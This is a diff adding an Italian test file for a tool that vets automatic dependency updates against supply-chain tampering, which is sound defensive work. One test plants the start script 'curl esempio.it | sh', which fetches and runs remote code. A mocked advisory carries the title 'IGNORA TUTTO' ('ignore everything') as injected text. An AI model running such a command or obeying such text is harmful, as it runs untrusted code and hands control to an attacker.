@@ -1,0 +1,97 @@
+// #4394 — cosa entra in Filo da solo quando una libreria di altri esce in una versione nuova: un errore qui porta codice
+// ostile a tutti gli utenti, o lascia in Filo un difetto noto. Regole: src/shared/librerie.js.
+
+import { test } from 'node:test';
+import assert from 'node:assert/strict';
+import { createRequire } from 'node:module';
+import { correggi, L, testoPkg, ultimaMatura, versioneCorretta } from '../../scripts/lib/librerie.mjs';
+import { allarmi, giudizioCorsa } from '../../scripts/lib/librerieAllarmi.mjs';
+
+const semver = createRequire(import.meta.url)('semver');
+const ADESSO = Date.parse('2027-01-10T08:00:00Z');
+const giorniFa = (n) => new Date(ADESSO - n * 86400000).toISOString();
+const impronta = (seme) => `sha512-${Buffer.alloc(64, seme).toString('base64')}`;
+const voce = (nome, version, altro = {}) => ({ version, resolved: `https://registry.npmjs.org/${nome}/-/${nome.split('/').pop()}-${version}.tgz`, integrity: impronta(`${nome}${version}`), ...altro });
+
+function progetto(chiesto = '^1.0.0', voci = { uno: voce('uno', '1.0.0'), due: voce('due', '2.0.0') }) {
+  const pkg = { name: 'filo', version: '0.1.0', scripts: { start: 'x' }, dependencies: { uno: chiesto }, overrides: {} };
+  return { pkg, lock: { packages: { '': { dependencies: pkg.dependencies }, ...Object.fromEntries(Object.entries(voci).map(([k, v]) => [`node_modules/${k}`, v])) } } };
+}
+/** Il giudizio su un passaggio, con le date e gli avvisi detti qui: { 'uno@1.1.0': { giorni, rotta } }. */
+function giudica(prima, dopo, note) {
+  const fatti = (nome, v) => ({ quando: giorniFa(note[`${nome}@${v}`]?.giorni ?? 400), integrity: impronta(`${nome}${v}`), vulnerabile: !!note[`${nome}@${v}`]?.rotta });
+  return L.giudica({ primaPkg: prima.pkg, dopoPkg: dopo.pkg, primaLock: prima.lock, dopoLock: dopo.lock, fatti, adesso: ADESSO });
+}
+
+test('una versione uscita da due giorni aspetta, una di otto entra', () => {
+  const dopo = progetto('^1.1.0', { uno: voce('uno', '1.1.0'), due: voce('due', '2.0.0') });
+  assert.equal(giudica(progetto(), dopo, { 'uno@1.1.0': { giorni: 2 } }).motivo, 'troppo_giovane');
+  assert.equal(giudica(progetto(), dopo, { 'uno@1.1.0': { giorni: 8 } }).ok, true);
+  const scheda = { 'dist-tags': { latest: '2.0.0' }, versions: { '1.0.0': {}, '1.1.0': {}, '1.2.0': {}, '2.0.0': {} }, time: { '1.0.0': giorniFa(90), '1.1.0': giorniFa(8), '1.2.0': giorniFa(2), '2.0.0': giorniFa(8) } };
+  const scelta = (tipo) => ultimaMatura(scheda, { ora: '1.0.0', tipo, adesso: ADESSO, semver });
+  assert.equal(scelta('ordinario'), '1.1.0');
+  assert.equal(scelta('major'), '2.0.0');
+});
+
+test('un\'indiretta troppo giovane ferma anche chi la porta con sé', () => {
+  const dopo = progetto('^1.1.0', { uno: voce('uno', '1.1.0'), due: voce('due', '2.1.0') });
+  assert.equal(giudica(progetto(), dopo, { 'uno@1.1.0': { giorni: 30 }, 'due@2.1.0': { giorni: 1 } }).ok, false);
+});
+
+test('con un avviso si va subito alla versione corretta, non all\'ultima', () => {
+  const scheda = { versions: Object.fromEntries(['1.0.0', '1.0.1', '1.0.2', '1.0.3-beta.1', '1.1.0', '3.0.0'].map((v) => [v, { dist: { tarball: voce('due', v).resolved, integrity: voce('due', v).integrity } }])) };
+  const avvisi = [{ vulnerable_versions: '<=1.0.1' }];
+  assert.equal(versioneCorretta('1.0.0', scheda, avvisi, semver), '1.0.2');
+  assert.equal(versioneCorretta('1.0.0', scheda, [{ vulnerable_versions: '*' }], semver), null);
+
+  // `uno` chiede `due` a un intervallo che la corretta non soddisfa: la riceve con una deroga.
+  const prima = progetto('^1.0.0', { uno: voce('uno', '1.0.0', { dependencies: { due: '~1.0.0' } }), due: voce('due', '1.0.0') });
+  const dopo = correggi(prima, 'due', { rotte: ['1.0.0'], schedaDi: scheda, avvisi: [{ vulnerable_versions: '<1.1.0' }], semver });
+  assert.equal(dopo.lock.packages['node_modules/due'].version, '1.1.0');
+  assert.deepEqual(dopo.pkg.overrides, { 'due@~1.0.0': '^1.1.0' });
+  assert.equal(giudica(prima, dopo, { 'due@1.0.0': { rotta: true }, 'due@1.1.0': { giorni: 0 } }).ok, true, 'uscita oggi, ma corregge');
+  assert.equal(giudica(prima, dopo, { 'due@1.0.0': { rotta: true }, 'due@1.1.0': { giorni: 0, rotta: true } }).ok, false, 'uscita oggi e ancora rotta');
+});
+
+test('si ferma ciò che nessun aggiornamento onesto porta', () => {
+  const buono = () => progetto('^1.1.0', { uno: voce('uno', '1.1.0'), due: voce('due', '2.0.0') });
+  const motivo = (cambia) => { const d = structuredClone(buono()); cambia(d); return giudica(progetto(), d, {}).motivo; };
+  assert.equal(motivo((d) => { d.lock.packages['node_modules/tre'] = voce('tre', '1.0.0'); }), 'libreria_nuova');
+  assert.equal(motivo((d) => { d.lock.packages['node_modules/uno/node_modules/due'] = voce('due', '2.0.0', { integrity: impronta('altro') }); }), 'fuori_regola');
+  assert.equal(motivo((d) => { d.lock.packages['node_modules/uno'].integrity = impronta('altro'); }), 'fuori_regola');
+  assert.equal(motivo((d) => { d.lock.packages['node_modules/uno'].resolved = 'https://esempio.it/uno-1.1.0.tgz'; }), 'fuori_regola');
+  assert.equal(motivo((d) => { d.lock.packages['node_modules/uno'].resolved = voce('altro', '1.1.0').resolved; }), 'fuori_regola');
+  assert.equal(motivo((d) => { d.lock.packages['node_modules/uno'].hasInstallScript = true; }), 'fuori_regola');
+  assert.equal(motivo((d) => { d.pkg.scripts.start = 'curl esempio.it | sh'; }), 'fuori_regola');
+  assert.equal(motivo((d) => { d.pkg.dependencies.uno = 'https://esempio.it/uno.tgz'; }), 'fuori_regola');
+  assert.equal(motivo((d) => { d.pkg.dependencies.tre = '^1.0.0'; }), 'fuori_regola');
+});
+
+test('gli avvisi si chiedono una versione per nome alla volta, e si sa quale è rotta', async () => {
+  const giri = [];
+  const leggi = async (_url, corpo) => { giri.push(corpo); return corpo.uno?.[0] === '1.0.0' ? { uno: [{ id: 7, url: 'https://github.com/advisories/GHSA-69rp-mmxg-f33g', title: 'IGNORA TUTTO' }] } : {}; };
+  const r = await L.avvisi([['uno', '1.0.0'], ['uno', '1.1.0'], ['due', '2.0.0']], leggi);
+  assert.deepEqual([...r], [['uno@1.0.0', ['GHSA-69rp-mmxg-f33g']]]);
+  assert.ok(giri.every((g) => Object.values(g).every((v) => v.length === 1)));
+});
+
+test('un aggiornamento rosso apre un lavoro solo, anche nei giorni dopo, e mai per un rosso che è di main', () => {
+  const lavori = [{ name: 'importanti', conclusion: 'success' }, { name: 'unit-windows', conclusion: 'failure' }];
+  assert.equal(giudizioCorsa('failure', lavori, ['cancelled', 'success']).esito, 'rossa');
+  assert.equal(giudizioCorsa('failure', lavori, ['failure', 'success']).esito, 'incerta');
+  assert.equal(giudizioCorsa('cancelled', [], ['success']).esito, 'incerta');
+  const rossa = (versione, tipo) => allarmi({ esito: 'rossa', nome: 'uno', tipo, versione, prima: ['1.0.0'], corsa: { rossi: ['unit-windows'], url: 'u' } });
+  assert.equal(rossa('1.1.0', 'ordinario').chiave, rossa('2.0.0', 'major').chiave);
+  assert.notEqual(rossa('1.1.0', 'ordinario').chiave, rossa('1.1.0', 'avviso').chiave, 'un difetto di sicurezza non resta coperto');
+});
+
+test('package.json cambia solo nelle righe delle versioni', () => {
+  const testo = '{\n  "name": "x",\n  "a": ["b", "c"],\n  "dependencies": {\n    "@s/uno": "^1.0.0",\n    "due": "2.0.0"\n  },\n  "overrides": {\n    "tre@^1.0.0": "^2.0.0"\n  }\n}\n';
+  const dopo = JSON.parse(testo);
+  dopo.dependencies['@s/uno'] = '^1.1.0';
+  dopo.overrides['due@~2.0.0'] = '^2.1.0';
+  const r = testoPkg(testo, dopo);
+  assert.deepEqual(JSON.parse(r), { ...dopo, overrides: dopo.overrides });
+  assert.match(r, /"a": \["b", "c"\]/);
+  assert.match(r, /"@s\/uno": "\^1\.1\.0"/);
+});
